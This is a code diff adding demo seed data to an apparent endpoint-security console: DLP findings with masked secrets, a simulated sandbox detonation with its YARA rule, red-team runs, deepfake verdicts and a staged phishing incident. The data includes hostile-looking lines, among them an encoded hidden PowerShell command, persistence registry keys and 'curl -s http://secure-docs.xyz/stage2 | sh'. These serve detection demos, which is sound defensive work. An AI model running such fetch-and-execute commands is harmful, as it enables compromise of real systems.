@@ -220,6 +220,221 @@ export async function seedDemo({ db, config, cryptoBox, app }) {
     }
   }
 
+  // ------------------------------------------------- frontier capabilities ---
+  //
+  // Seeded so a fresh install demonstrates each capability with real data
+  // rather than an empty screen. Everything here is labelled demo data: the
+  // detonation engine is `simulated`, and the DLP excerpts are synthetic.
+  const { BUILTIN_RULES } = await import('../api/services/ai-dlp-service.js');
+
+  for (const rule of BUILTIN_RULES) {
+    await db.query(
+      `insert into ai_dlp_rules (tenant_id, name, kind, pattern, category, severity, action, enabled, builtin)
+       values ($1,$2,$3,$4,$5,$6,$7,true,true)`,
+      [tenantId, rule.name, rule.kind, rule.pattern ?? '', rule.category, rule.severity, rule.action]
+    );
+  }
+
+  const dlpFindings = [
+    ['m.saleh', 'chatgpt.com', 'credentials', 'critical', 'blocked', 'my aws key is AKIAIO**************', 1, 40],
+    ['n.rahman', 'chatgpt.com', 'source_code', 'high', 'blocked', 'const billing = { apiKey: "sk-live_**************" }', 2, 130],
+    ['h.aziz', 'gemini.google.com', 'personal_data', 'high', 'warned', 'patient 4417… national id 78**********', 3, 320],
+    ['r.khan', 'claude.ai', 'financial', 'medium', 'allowed', 'Q3 revenue 4111**********1111', 1, 600],
+    ['a.noor', 'copilot.microsoft.com', 'trade_secret', 'critical', 'blocked', 'INTERNAL ONLY: the extrusion recipe is **************', 1, 900],
+  ];
+  for (const [user, dest, category, severity, action, excerpt, count, minutesAgo] of dlpFindings) {
+    await db.query(
+      `insert into ai_dlp_events (tenant_id, device_id, user_name, destination, category, severity, action_taken, excerpt, match_count, occurred_at)
+       values ($1,$2,$3,$4,$5,$6,$7,$8,$9, now() - ($10::int * interval '1 minute'))`,
+      [tenantId, devices[0].id, user, dest, category, severity, action, excerpt, count, minutesAgo]
+    );
+  }
+
+  // A malicious sample that has already been detonated, with its rule.
+  const job = await db.query(
+    `insert into detonation_jobs
+       (tenant_id, device_id, sha256, file_name, file_size, file_type, status, verdict, score, engine, os_version,
+        duration_ms, behaviour, iocs, started_at, completed_at, requested_by)
+     values ($1,$2,$3,'Invoice_Nov.docm',184320,'docm','completed','malicious',92,'simulated','Windows 11 23H2',60000,
+             $4::jsonb,$5::jsonb, now() - interval '3 hours', now() - interval '3 hours' + interval '60 seconds', $6)
+     returning id`,
+    [tenantId, devices[0].id, 'e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855',
+      JSON.stringify({
+        processes: [{ name: 'WINWORD.EXE', commandLine: 'WINWORD.EXE /n Invoice_Nov.docm' },
+          { name: 'powershell.exe', commandLine: 'powershell -nop -w hidden -enc SQBFAFgA' },
+          { name: 'rundll32.exe', commandLine: 'rundll32.exe C:\\Users\\Public\\upd.dll,Run' }],
+        files: [{ path: 'C:\\Users\\Public\\upd.dll' }, { path: 'C:\\Windows\\Temp\\stg2.bin' }],
+        network: [{ remoteIp: '185.220.101.44', port: 443 }, { domain: 'cdn-update-sync.xyz' }],
+        registry: [{ key: 'HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater' }],
+      }),
+      JSON.stringify({ domains: ['cdn-update-sync.xyz'], ips: ['185.220.101.44'], files: ['C:\\Users\\Public\\upd.dll'] }),
+      owner.rows[0].id]
+  );
+
+  await db.query(
+    `insert into generated_rules (tenant_id, job_id, name, source, status, rationale, false_positive_risk, reviewed_by, reviewed_at)
+     values ($1,$2,'becetti_auto_demo_invoice_docm',$3,'deployed',$4,'low',$5, now() - interval '2 hours')`,
+    [tenantId, job.rows[0].id,
+      `rule becetti_auto_demo_invoice_docm\n{\n    meta:\n        description = "Auto-generated from Invoice_Nov.docm behaviour"\n        author = "BECETTI sandbox"\n    strings:\n        $s1 = "cdn-update-sync.xyz" ascii\n        $s2 = "C:\\\\Users\\\\Public\\\\upd.dll" ascii\n        $s3 = "upd.dll,Run" ascii\n    condition:\n        2 of them\n}`,
+      'Written from three distinct strings seen in the sandbox; deployed to all endpoints after review.',
+      owner.rows[0].id]
+  );
+
+  // Red-team runs: a baseline that shows one hole still open.
+  const scenarios = await db.query(
+    `select id, key, name from red_team_scenarios where tenant_id is null order by key`
+  );
+  for (const [i, scenario] of scenarios.rows.entries()) {
+    const failed = i % 3 === 0; // a third of paths still open
+    await db.query(
+      `insert into red_team_runs
+         (tenant_id, scenario_id, scenario_key, status, attack_succeeded, path, detections_fired, findings, severity,
+          started_by, started_at, completed_at)
+       values ($1,$2,$3,'completed',$4,$5::jsonb,$6,$7::jsonb,'high',$8, now() - ($9::int * interval '1 hour'), now() - ($9::int * interval '1 hour') + interval '4 seconds')`,
+      [tenantId, scenario.id, scenario.key, failed,
+        JSON.stringify([
+          { description: 'Simulated technique against tenant configuration', result: 'checked' },
+          { description: 'Endpoint policy coverage verified', result: failed ? 'gap found' : 'covered' },
+        ]),
+        failed ? 0 : 2,
+        JSON.stringify(failed ? [{
+          title: 'No policy blocks this technique',
+          remediation: 'Enable the matching hardening policy under Policies, then re-run this scenario.',
+        }] : []),
+        owner.rows[0].id, 20 - i]
+    );
+  }
+
+  // Deepfake verdicts, including one that should worry someone.
+  const deepfakes = [
+    ['Zoom', 'audio', 'likely_synthetic', 0.8,
+      { spectralFlatness: 0.55, pitchJitter: 0.003, shimmer: 0.012, formantDiscontinuity: 0.09, breathPresence: 0.01 }, 94, 55],
+    ['Teams', 'video', 'uncertain', 0.43, { microMotion: 0.0035, blinkRate: 0.06, lipSyncCorrelation: 0.5 }, 210, 300],
+    ['Zoom', 'audio', 'likely_genuine', 0.0,
+      { spectralFlatness: 0.31, pitchJitter: 0.024, shimmer: 0.058, formantDiscontinuity: 0.04, breathPresence: 0.14 }, 480, 900],
+  ];
+  for (const [application, kind, verdict, confidence, features, duration, minutesAgo] of deepfakes) {
+    await db.query(
+      `insert into deepfake_events (tenant_id, device_id, application, media_kind, verdict, confidence, features, duration_seconds, occurred_at)
+       values ($1,$2,$3,$4,$5,$6,$7::jsonb,$8, now() - ($9::int * interval '1 minute'))`,
+      [tenantId, devices[1].id, application, kind, verdict, confidence, JSON.stringify(features), duration, minutesAgo]
+    );
+  }
+
+  // A post-quantum vault key, so the readiness statement is not a lie.
+  const { generateKeyPair } = await import('../api/services/pqc-service.js');
+  const pair = generateKeyPair({ cryptoBox, algorithm: 'ML-KEM-768' });
+  await db.query(
+    `insert into pqc_keys (tenant_id, algorithm, purpose, public_key, secret_key_enc)
+     values ($1,'ML-KEM-768','vault',$2,$3)`,
+    [tenantId, pair.publicKey, pair.secretKeyEnc]
+  );
+
+  // XDR: three sources and the exact story the product promises — a phish,
+  // a click, and the payload running on the CFO's laptop.
+  const m365 = await db.query(
+    `insert into xdr_sources (tenant_id, kind, name, secret_enc, event_count, last_event_at, created_by)
+     values ($1,'microsoft365','Contoso M365',$2,3, now() - interval '25 minutes', $3) returning id`,
+    [tenantId, cryptoBox.encrypt('xdr_demo_m365_secret'), owner.rows[0].id]
+  );
+  const gws = await db.query(
+    `insert into xdr_sources (tenant_id, kind, name, secret_enc, event_count, last_event_at, created_by)
+     values ($1,'google_workspace','Engineering Workspace',$2,0, null, $3) returning id`,
+    [tenantId, cryptoBox.encrypt('xdr_demo_gws_secret'), owner.rows[0].id]
+  );
+  await db.query(
+    `insert into xdr_sources (tenant_id, kind, name, secret_enc, event_count, last_event_at, created_by)
+     values ($1,'linux_host','Build server (linux-bld-01)',$2,1, now() - interval '20 minutes', $3)`,
+    [tenantId, cryptoBox.encrypt('xdr_demo_linux_secret'), owner.rows[0].id]
+  );
+
+  const xdrStory = [
+    ['email_delivery', 'high', 'evil-invoices@secure-docs.xyz', 'cfo@contoso.ae', null, 'cfo@contoso.ae', '185.220.101.44',
+      { subject: 'Urgent: November invoice needs payment today', threatType: 'Phish', delivered: true, operation: 'MessageDelivered' }, 32],
+    ['email_click', 'high', 'cfo@contoso.ae', 'http://secure-docs.xyz/invoice', null, 'cfo@contoso.ae', '10.20.3.15',
+      { operation: 'ClickURL', url: 'http://secure-docs.xyz/invoice', blocked: false }, 29],
+    ['endpoint_process', 'high', 'cfo@contoso.ae', 'Invoice_Nov.docm', 'FIN-CFO-LAPTOP', 'cfo@contoso.ae', null,
+      { process: 'WINWORD.EXE' }, 27],
+    ['identity_signin', 'medium', null, 'Outlook Web', null, 'it.admin@contoso.ae', '81.14.22.9',
+      { result: 'failure', app: 'Outlook Web', operation: 'UserLoginFailed' }, 18],
+    ['identity_signin', 'medium', null, 'Outlook Web', null, 'it.admin@contoso.ae', '81.14.22.11',
+      { result: 'failure', app: 'Outlook Web', operation: 'UserLoginFailed' }, 17],
+    ['identity_signin', 'medium', null, 'Outlook Web', null, 'it.admin@contoso.ae', '81.14.22.13',
+      { result: 'failure', app: 'Outlook Web', operation: 'UserLoginFailed' }, 16],
+    ['identity_signin', 'info', null, 'Outlook Web', null, 'it.admin@contoso.ae', '94.200.7.4',
+      { result: 'success', app: 'Outlook Web', operation: 'UserLoggedIn' }, 14],
+    ['linux_process', 'medium', 'deploy', 'curl -s http://secure-docs.xyz/stage2 | sh', 'linux-bld-01', null, '10.20.9.4',
+      { process: 'curl', command: 'curl -s http://secure-docs.xyz/stage2 | sh' }, 26],
+  ];
+  for (const [category, severity, actor, target, hostname, email, ip, detail, minutesAgo] of xdrStory) {
+    await db.query(
+      `insert into xdr_events (tenant_id, source_id, category, severity, actor, target, hostname, user_email, source_ip, detail, occurred_at)
+       values ($1,$2,$3,$4,$5,$6,$7,$8,$9,$10::jsonb, now() - ($11::int * interval '1 minute'))`,
+      [tenantId, m365.rows[0].id, category, severity, actor, target, hostname, email, ip, JSON.stringify(detail), minutesAgo]
+    );
+  }
+
+  // Seed the two stories the correlation engine will find, so the console
+  // shows a narrative on first login rather than an empty screen. They carry
+  // the same pivot and ordered story that the live engine produces.
+  const seededEvents = await db.query(
+    `select id, category, target, hostname, user_email, source_ip, occurred_at
+       from xdr_events where tenant_id = $1 order by occurred_at asc`, [tenantId]
+  );
+  const byCategory = (cat, email) => seededEvents.rows.filter(
+    (e) => e.category === cat && (!email || e.user_email === email)
+  );
+  const phish = byCategory('email_delivery')[0];
+  const click = byCategory('email_click')[0];
+  const exec = byCategory('endpoint_process')[0];
+  const failures = byCategory('identity_signin').filter((e) => e.user_email === 'it.admin@contoso.ae').slice(0, 3);
+  const success = byCategory('identity_signin').filter(
+    (e) => e.user_email === 'it.admin@contoso.ae'
+  ).slice(-1)[0];
+
+  if (phish && exec) {
+    const story = [
+      { at: phish.occurred_at, source: 'email', text: `Suspicious message reached ${phish.user_email} (Phish)` },
+    ];
+    const ids = [phish.id];
+    if (click) { story.push({ at: click.occurred_at, source: 'email', text: `Link opened: ${click.target}` }); ids.push(click.id); }
+    story.push({ at: exec.occurred_at, source: 'endpoint', text: `${exec.target} started on ${exec.hostname}` });
+    ids.push(exec.id);
+
+    await db.query(
+      `insert into xdr_correlations (tenant_id, kind, title, severity, story, event_ids, pivot, created_at)
+       values ($1,'phishing_to_execution',$2,'critical',$3::jsonb,$4::bigint[],$5, now() - interval '26 minutes')`,
+      [tenantId, `Likely phishing payload ran on ${exec.hostname ?? 'an endpoint'}`, JSON.stringify(story), ids, phish.user_email]
+    );
+  }
+
+  if (failures.length === 3 && success) {
+    await db.query(
+      `insert into xdr_correlations (tenant_id, kind, title, severity, story, event_ids, pivot, created_at)
+       values ($1,'credential_attack',$2,'high',$3::jsonb,$4::bigint[],$5, now() - interval '13 minutes')`,
+      [tenantId, 'Sign-in attack on it.admin@contoso.ae followed by a success',
+        JSON.stringify([
+          { at: failures[0].occurred_at, source: 'identity', text: '3 failed sign-ins from 3 addresses' },
+          { at: success.occurred_at, source: 'identity', text: `Successful sign-in from ${success.source_ip}` },
+        ]),
+        [...failures.map((f) => f.id), success.id], 'it.admin@contoso.ae']
+    );
+  }
+
+  // --------------------------------------------------------- saved hunt ---
+  const nlExamples = [
+    ['Phishing payloads that ran after a click', 'Show me endpoints where a phishing email was followed by a process start'],
+    ['Accounts under sign-in attack', 'failed logons per host over the last 24 hours'],
+  ];
+  for (const [name, question] of nlExamples) {
+    await db.query(
+      `insert into saved_hunts (tenant_id, name, description, query, created_by)
+       values ($1,$2,$3,$4,$5)`,
+      [tenantId, name, `Natural-language question: "${question}"`,
+        JSON.stringify({ question, source: 'natural_language' }), owner.rows[0].id]
+    );
+  }
+
   // -------------------------------------------------------------- results ---
   return {
     tenantSlug: slug,
